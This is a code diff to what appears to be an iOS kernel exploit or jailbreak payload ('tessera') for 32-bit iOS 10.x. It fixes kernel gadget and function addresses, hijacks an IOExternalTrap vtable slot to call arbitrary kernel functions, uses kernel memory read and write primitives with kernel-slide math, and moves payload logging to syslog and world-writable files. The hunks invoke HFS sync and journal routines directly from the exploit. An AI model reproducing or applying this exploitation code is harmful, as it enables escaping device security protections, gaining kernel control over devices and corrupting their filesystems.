@@ -773,14 +773,29 @@ static void tf_write(char *path, const char *body, int len, int mode)
     NSLog(@"TESSERA-WRITE %s len=%d", path, len);
 }
 
+extern void syslog(int pri, const char *fmt, ...);
+
 static void tf_mlog(const char *line)
 {
-    int fd = open("/var/mobile/Media/tessera.log", O_CREAT | O_WRONLY | O_APPEND, 0644);
-    if (fd < 0) return;
-    tf_put(fd, line, strlen(line));
-    tf_put(fd, "\n", 1);
-    fsync(fd);
-    close(fd);
+    /* syslog is the reliable channel: the file below can become unwritable
+       (root-owned / sandboxed) and then every stage goes silent. */
+    syslog(3, "TESS %s", line);
+    /* the old path is root-owned and no longer writable from the payload;
+       fall back to files mobile can create */
+    static const char *paths[] = {
+        "/var/mobile/Media/tessera.log",
+        "/var/mobile/Media/tl2.log",
+        "/var/mobile/Media/tl3.log",
+    };
+    for (unsigned pi = 0; pi < sizeof paths / sizeof paths[0]; pi++) {
+        int fd = open(paths[pi], O_CREAT | O_WRONLY | O_APPEND, 0666);
+        if (fd < 0) continue;
+        tf_put(fd, line, strlen(line));
+        tf_put(fd, "\n", 1);
+        fsync(fd);
+        close(fd);
+        return;
+    }
 }
 
 static mach_port_t tf_root(uint32_t *kb_out, uint32_t *mp_out)
@@ -847,7 +862,7 @@ static const char *tf_rescue_plist =
    IOExternalTrap*, which is why the {object, func, adjust} triple lives there.
    Every call must stay inside this process while the connection is open. */
 #define KX_SLOT_TRAP   0xE1u        /* vtable slot, offset 0x384 */
-#define KX_GADGET_LDR  0x2d0d45u    /* 0x802D1D45: ldr r0,[r0,#0xc]; bx lr */
+#define KX_GADGET_LDR  0x802D1D45u  /* ldr r0,[r0,#0xc]; bx lr (static VA) */
 #define KX_IP_KOBJECT  0x48u        /* kport_t.ip_kobject, 10.x 32-bit */
 
 static mach_port_t g_kx_uc;
@@ -1286,19 +1301,19 @@ int tessera_run(unsigned char *data, unsigned len)
         int kx = kx_init(tp, (uint32_t)kb);
         if (kx == 0) {
             uint32_t ks = kslide_of(kb);
-            uint32_t ctx = kx_call(ks + 0x11307f, 1, 0, 0, 0, 0, 0, 0);
+            uint32_t ctx = kx_call(ks + 0x8011307fu, 1, 0, 0, 0, 0, 0, 0);
             snprintf(kl, sizeof kl, "kx: ctx=0x%x", ctx);
             tf_mlog(kl);
             if (ctx >= 0x80000000u) {
                 uint32_t w = 0;
                 kvread32(tp, dmp + 0xb0, &w);
                 kvwrite32(tp, dmp + 0xb0, w | 0x00010000u);   /* dirty again */
-                uint32_t r1 = kx_call(ks + 0x117cc49, dmp, 1, ctx, 0, 0, 0, 0); /* hfs_sync */
+                uint32_t r1 = kx_call(ks + 0x8117dc49u, dmp, 1, ctx, 0, 0, 0, 0); /* hfs_sync */
                 journal_log(tp, dmp, "post-sync");
-                uint32_t rv = kx_call(ks + 0x11801c5, dmp, 1, 0, 0, 0, 0, 0); /* flushvolumeheader(WAIT) */
-                uint32_t r2 = kx_call(ks + 0x118e7cd, dmp, 1, 0, 0, 0, 0, 0); /* JOURNAL_META */
+                uint32_t rv = kx_call(ks + 0x811801c5u, dmp, 1, 0, 0, 0, 0, 0); /* flushvolumeheader(WAIT) */
+                uint32_t r2 = kx_call(ks + 0x8118f7cdu, dmp, 1, 0, 0, 0, 0, 0); /* JOURNAL_META */
                 journal_log(tp, dmp, "post-meta");
-                uint32_t r3 = kx_call(ks + 0x118e7cd, dmp, 3, 0, 0, 0, 0, 0); /* CACHE */
+                uint32_t r3 = kx_call(ks + 0x8118f7cdu, dmp, 3, 0, 0, 0, 0, 0); /* CACHE */
                 journal_log(tp, dmp, "post-cache");
                 snprintf(kl, sizeof kl, "kx: sync=%u vh=%u meta=%u cache=%u",
                          r1, rv, r2, r3);
